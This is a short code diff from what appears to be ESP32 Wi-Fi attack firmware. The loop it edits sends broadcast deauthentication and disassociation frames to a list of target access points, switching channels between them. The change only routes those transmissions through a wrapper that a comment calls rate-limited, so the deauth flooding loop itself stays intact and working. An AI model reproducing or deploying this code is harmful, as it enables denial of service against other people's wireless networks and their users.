@@ -4,6 +4,7 @@
 #include "input_validator.h"
 #include <WiFi.h>
 #include <esp_wifi.h>
+#include "radio_tx.h"  // phantom_safe_tx — enforced rate-limited TX
 #include "frames.h"
 #include "module.h"
 #include "safety.h"
@@ -34,10 +35,10 @@ static void dm_run(void *) {
       esp_wifi_set_channel(dm_targets[i].ch, WIFI_SECOND_CHAN_NONE);
       vTaskDelay(pdMS_TO_TICKS(2));
       size_t n = f_deauth(f, BC, dm_targets[i].bssid, 7);
-      esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+      phantom_safe_tx(WIFI_IF_AP, f, n, false);
       dm_sent++;
       n = f_disassoc(f, BC, dm_targets[i].bssid, 8);
-      esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+      phantom_safe_tx(WIFI_IF_AP, f, n, false);
       dm_sent++;
     }
     vTaskDelay(pdMS_TO_TICKS(5));
